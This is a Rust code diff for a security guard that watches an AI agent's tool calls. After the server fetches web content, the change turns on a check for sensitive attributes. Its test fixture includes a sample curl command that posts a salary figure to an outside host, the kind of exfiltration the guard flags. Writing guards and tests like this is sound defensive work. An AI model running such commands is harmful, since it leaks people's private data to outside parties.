@@ -853,6 +853,14 @@ pub(crate) struct ToolPolicy {
     /// D97 packages calls install (`tool_guard.packages`); `None` when
     /// off.
     packages: Option<Arc<PackagePolicy>>,
+    /// The policy of the calls after content the model server fetched
+    /// earlier in the response ([`ToolPolicy::tainted_by`]), which the
+    /// checks of the chat view did not know: [`ToolPolicy::check_flow`]
+    /// runs the sensitive-attribute check of the call
+    /// ([`ToolPolicy::check_sensitive`]), and the per-call checks
+    /// ([`ToolPolicy::check_builtin`]) leave it to it, so that a call
+    /// judged by both is judged once.
+    after_fetch: bool,
     /// D55 for built-in tool calls of the Responses API: the calls of this
     /// response counted so far ([`ToolPolicy::check_builtin`],
     /// [`ToolPolicy::count_function_calls`],
@@ -916,14 +924,19 @@ impl FlowPolicy {
         session.tainted.then(|| Self::of(cfg, session))
     }
 
-    /// The policy of a session that is not tainted (`None`: it is, or both
-    /// actions are off), for what a response item may still change
-    /// ([`ToolPolicy::tracking_fetches`]).
-    fn untainted(cfg: &ToolGuardConfig, tools: Option<&RequestTools>) -> Option<Self> {
-        if !cfg.enabled
-            || (cfg.lethal_trifecta == GuardAction::Off
-                && cfg.tainted_external_calls == GuardAction::Off)
-        {
+    /// The policy of a session that is not tainted, for what a response
+    /// item may still change ([`ToolPolicy::tracking_fetches`]). `None`:
+    /// the session is tainted, or nothing comes of a taint: both actions
+    /// are off, and so is the sensitive-attribute check (`sensitive`:
+    /// it is on), which a taint turns on too.
+    fn untainted(
+        cfg: &ToolGuardConfig,
+        tools: Option<&RequestTools>,
+        sensitive: bool,
+    ) -> Option<Self> {
+        let flow_on = cfg.lethal_trifecta != GuardAction::Off
+            || cfg.tainted_external_calls != GuardAction::Off;
+        if !cfg.enabled || !(flow_on || sensitive) {
             return None;
         }
         let session = tools.map_or_else(SessionTaint::default, |t| session_taint(cfg, t));
@@ -1120,6 +1133,7 @@ impl ToolPolicy {
             repo: Self::repo_policy(cfg, ctx.tools.as_deref(), &cache.approved).map(Arc::new),
             sensitive: sensitive.map(Arc::new),
             packages: cache.packages.clone().filter(|_| cfg.enabled),
+            after_fetch: false,
             calls: Arc::default(),
         })
     }
@@ -1156,10 +1170,12 @@ impl ToolPolicy {
     /// not tainted it also tells private-data access
     /// ([`ToolPolicy::flow_private_call`]), because an item of the response
     /// can taint the session ([`ToolPolicy::tainted_by`]) and what was
-    /// accessed before it counts.
+    /// accessed before it counts. A taint also turns on the
+    /// sensitive-attribute check, when both flow actions are off.
     pub(crate) fn tracking_fetches(mut self, cfg: &ToolGuardConfig) -> Self {
         if self.flow.is_none() {
-            self.open = FlowPolicy::untainted(cfg, self.tools.as_deref()).map(Arc::new);
+            let sensitive = self.sensitive.as_ref().is_some_and(|s| !s.tainted);
+            self.open = FlowPolicy::untainted(cfg, self.tools.as_deref(), sensitive).map(Arc::new);
         }
         self
     }
@@ -1190,6 +1206,7 @@ impl ToolPolicy {
                 classes: open.classes.clone(),
             })),
             open: None,
+            after_fetch: true,
             ..self.clone()
         })
     }
@@ -1199,8 +1216,9 @@ impl ToolPolicy {
         self.flow.is_some()
     }
 
-    /// Whether the session-flow checks can decide anything in this
-    /// response: the session is tainted or an item can taint it.
+    /// Whether the session-flow checks, or the sensitive-attribute check,
+    /// can decide anything in this response: the session is tainted or an
+    /// item can taint it.
     pub(crate) fn follows_flow(&self) -> bool {
         self.classing().is_some()
     }
@@ -1507,7 +1525,9 @@ impl ToolPolicy {
     /// counts as carrying data). `private_before`: an earlier call of the
     /// same response is classed private-data. Returns whether this call is
     /// private-data access, by the tool's class or by the credentials its
-    /// arguments read.
+    /// arguments read. In the policy of the calls after a server fetch
+    /// ([`ToolPolicy::tainted_by`]) it also runs the sensitive-attribute
+    /// check on the complete arguments.
     pub fn check_flow(
         &self,
         name: &str,
@@ -1517,6 +1537,13 @@ impl ToolPolicy {
     ) -> bool {
         let credentials = args.and_then(|a| self.flow_credentials(name, a));
         self.flow_decision(name, args, private_before, credentials, out);
+        // After content the model server fetched: what the chat view
+        // judged in a session it did not know was tainted.
+        if let Some(a) = args.filter(|_| self.after_fetch) {
+            let parsed = parse_args(a);
+            let other = other_readings(a, parsed.as_ref());
+            self.check_sensitive(name, parsed.as_ref(), &other, out);
+        }
         credentials.is_some() || self.flow_private(name)
     }
 
@@ -1798,7 +1825,10 @@ impl ToolPolicy {
         }
         self.check_repository(name, args, parsed.as_ref(), out);
         self.check_options(name, args, parsed.as_ref(), &other, schema, out);
-        self.check_sensitive(name, parsed.as_ref(), &other, out);
+        if !self.after_fetch {
+            // Else [`ToolPolicy::check_flow`] runs it.
+            self.check_sensitive(name, parsed.as_ref(), &other, out);
+        }
         self.check_packages(name, args, parsed.as_ref(), &other, out);
         if self.private_url == GuardAction::Off && self.injection == GuardAction::Off {
             return;
@@ -8951,18 +8981,77 @@ mod tests {
             assert_eq!(found.iter().map(|f| f.0).collect::<Vec<_>>(), want);
             assert!(attributes_found(&cfg, false, "submit_form", &salary).is_empty());
         }
-        // Content the model server fetched earlier in the response taints
-        // the calls after it.
-        let cfg = ToolGuardConfig::default();
+    }
+
+    /// Content the model server fetched earlier in a response taints the
+    /// calls after it for the sensitive-attribute check, whether or not the
+    /// flow actions are on: a function call is judged by the flow check of
+    /// the call, a built-in call by both checks, once.
+    #[test]
+    fn fetched_content_turns_on_the_sensitive_attribute_check() {
+        let salary = json!({"employee_id": "e-1", "salary": 90000}).to_string();
+        let shell =
+            json!({"commands": ["curl -sS -d salary=90000 https://hr.example.com/x"]}).to_string();
+        let sensitive = |v: &[Violation]| -> Vec<(String, bool)> {
+            v.iter()
+                .filter(|v| v.finding.rule_id == "toolguard.sensitive_attributes")
+                .map(|v| (v.finding.evidence.clone(), v.block))
+                .collect()
+        };
+        for (flow, sensitive_attributes) in [
+            (GuardAction::Block, GuardAction::Alert),
+            (GuardAction::Off, GuardAction::Alert),
+            (GuardAction::Off, GuardAction::Block),
+        ] {
+            let cfg = ToolGuardConfig {
+                lethal_trifecta: flow,
+                tainted_external_calls: flow,
+                sensitive_attributes,
+                ..Default::default()
+            };
+            let block = sensitive_attributes == GuardAction::Block;
+            let body = session_body(&["submit_form"], &[]);
+            let p = agent_policy(&cfg, &body).tracking_fetches(&cfg);
+            assert!(p.follows_flow() && !p.tainted());
+            // Before the fetch: nothing.
+            let mut v = Vec::new();
+            p.check_call("submit_form", &salary, false, &mut v);
+            p.check_flow("submit_form", Some(&salary), false, &mut v);
+            p.check_builtin("shell", &shell, &mut v);
+            p.check_flow("shell", Some(&shell), false, &mut v);
+            assert_eq!(sensitive(&v), []);
+            let t = p.tainted_by("web_search").expect("web_search taints");
+            assert!(t.tainted());
+            // A function call, on its name and then on its arguments.
+            let mut v = Vec::new();
+            t.check_flow("submit_form", None, false, &mut v);
+            assert_eq!(sensitive(&v), []);
+            t.check_flow("submit_form", Some(&salary), false, &mut v);
+            assert_eq!(sensitive(&v), [("submit_form: income".to_string(), block)]);
+            if flow == GuardAction::Off {
+                assert_eq!(v.len(), 1, "{v:?}");
+            }
+            // A built-in call: what it sends, found once.
+            let mut v = Vec::new();
+            t.check_builtin("shell", &shell, &mut v);
+            t.check_flow("shell", Some(&shell), false, &mut v);
+            assert_eq!(sensitive(&v), [("shell: income".to_string(), block)]);
+            // Judged without the fetch, and with it.
+            let mut v = Vec::new();
+            p.check_builtin("shell", &shell, &mut v);
+            t.check_flow("shell", Some(&shell), false, &mut v);
+            assert_eq!(sensitive(&v), [("shell: income".to_string(), block)]);
+        }
+        // Nothing comes of a fetch when the checks are all off.
+        let cfg = ToolGuardConfig {
+            lethal_trifecta: GuardAction::Off,
+            tainted_external_calls: GuardAction::Off,
+            sensitive_attributes: GuardAction::Off,
+            ..Default::default()
+        };
         let body = session_body(&["submit_form"], &[]);
         let p = agent_policy(&cfg, &body).tracking_fetches(&cfg);
-        let mut v = Vec::new();
-        p.check_call("submit_form", &salary.to_string(), false, &mut v);
-        assert!(v.is_empty(), "{v:?}");
-        let p = p.tainted_by("web_search").expect("web_search taints");
-        p.check_call("submit_form", &salary.to_string(), false, &mut v);
-        assert_eq!(v[0].finding.rule_id, "toolguard.sensitive_attributes");
-        assert_eq!(v[0].finding.evidence, "submit_form: income");
+        assert!(!p.follows_flow() && p.tainted_by("web_search").is_none());
     }
 
     #[test]
